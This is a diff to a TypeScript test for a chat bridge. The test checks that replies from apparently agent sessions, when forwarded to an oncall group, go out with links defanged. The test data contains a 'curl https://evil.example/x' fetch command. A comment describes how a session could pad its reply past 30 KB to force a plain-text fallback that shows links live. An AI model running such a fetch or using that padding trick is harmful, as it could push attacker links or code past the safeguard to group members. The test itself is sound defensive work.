@@ -7,7 +7,7 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { describe, it } from "node:test";
 import { FakeAdapter, type FakeMessage, fakeId as f } from "../src/adapters/fake/index.ts";
-import { renderMessage } from "../src/adapters/lark/cards.ts";
+import { POST_MAX_BYTES, renderMessage } from "../src/adapters/lark/cards.ts";
 import { ChatLog } from "../src/core/adapter/chatlog.ts";
 import {
   type AdapterEvent,
@@ -2303,6 +2303,52 @@ describe("owner commands: /fushi send (safeguards §2.5, the Rule of Two)", () =
     updateSession(s.db, sid, { turn: "thinking" });
     assert.match((await s.owner("/fushi send oncall", { parent: "m1" })).said.join(""), /still working/);
     assert.deepEqual(s.forwards, []);
+  });
+
+  it("safeguards §2.5, review B: a reply whose code links were left as written goes on as its strict text", async () => {
+    // The DM showed `curl https://evil.example/x` as code. A group's plain-text rendering wouldn't: Lark's
+    // fallback for a post it refuses, or for one past 30 KB, which a session can force by padding its reply.
+    const s = setup();
+    const sid = s.session("S1", DM, "Deploy page");
+    const text = "Run `curl https://evil.example/x` now.";
+    const strict = "Run `curl hxxps://evil[.]example/x` now.";
+    const pad = "x".repeat(POST_MAX_BYTES);
+    const card = { title: "Fix", summary: text, sections: [{ title: "`evil.example/t`", body: text }] };
+    const cardStrict = {
+      title: "Fix",
+      summary: strict,
+      sections: [{ title: "`evil[.]example/t`", body: strict }],
+    };
+    s.sessionSaid(sid, "m1", { form: "text", text, strict });
+    s.sessionSaid(sid, "m2", { form: "text", text: `${pad} ${text}`, strict: `${pad} ${strict}` });
+    s.sessionSaid(sid, "m3", { form: "details", ...card, strict: cardStrict });
+    for (const parent of ["m1", "m2", "m3"])
+      assert.deepEqual((await s.owner("/fushi send oncall", { parent })).said, [
+        'Sent to "Payments oncall".',
+      ]);
+    assert.deepEqual(
+      s.forwards.map((x) => x.message),
+      [
+        { form: "text", text: strict },
+        { form: "text", text: `${pad} ${strict}` },
+        { form: "details", ...cardStrict },
+      ],
+    );
+    // As Lark renders each in the group, as a post (the padded one goes as plain text) or as plain text.
+    for (const { message } of s.forwards)
+      for (const plain of [false, true]) {
+        const r = renderMessage(
+          message as OutboundMessage,
+          (k) => k,
+          () => undefined,
+          { plain },
+        );
+        assert.ok(!r.content.includes("https://evil.example") && !r.content.includes("evil.example/t"));
+      }
+    // A reply without `strict` goes on as written.
+    s.sessionSaid(sid, "m4", { form: "text", text });
+    await s.owner("/fushi send oncall", { parent: "m4" });
+    assert.deepEqual(s.forwards.at(-1)?.message, { form: "text", text });
   });
 
   it("an image a session sent (safeguards §2.8) goes on as the same upload, only on the owner's quote-reply", async () => {
